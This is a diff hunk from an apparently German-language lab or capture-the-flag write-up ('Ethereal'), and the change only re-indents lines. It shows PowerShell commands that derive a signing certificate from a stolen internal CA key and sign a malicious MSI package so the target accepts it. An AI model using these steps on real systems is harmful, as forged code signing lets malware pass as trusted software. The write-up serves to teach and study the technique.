@@ -53,8 +53,8 @@ light.exe -out C:\tmp\Ethereal\rick.msi C:\tmp\wix.wixobj
 Der Ziel-Workflow akzeptierte Pakete, die von einer kompromittierten internen CA signiert wurden. In der Dokumentation wurde aus der wiederhergestellten `MyCA.cer`/`MyCA.pvk` ein Signaturzertifikat abgeleitet, eine PFX erstellt und die MSI signiert:<sup>[[1]](#references)</sup>
 ```powershell
 makecert.exe -n "CN=Ethereal" -pe -cy end `
--ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
--sv C:\tmp\rick.pvk C:\tmp\rick.cer
+  -ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
+  -sv C:\tmp\rick.pvk C:\tmp\rick.cer
 pvk2pfx.exe -pvk C:\tmp\rick.pvk -spc C:\tmp\rick.cer -pfx C:\tmp\rick.pfx
 signtool.exe sign /f C:\tmp\rick.pfx C:\tmp\Ethereal\rick.msi
 ```
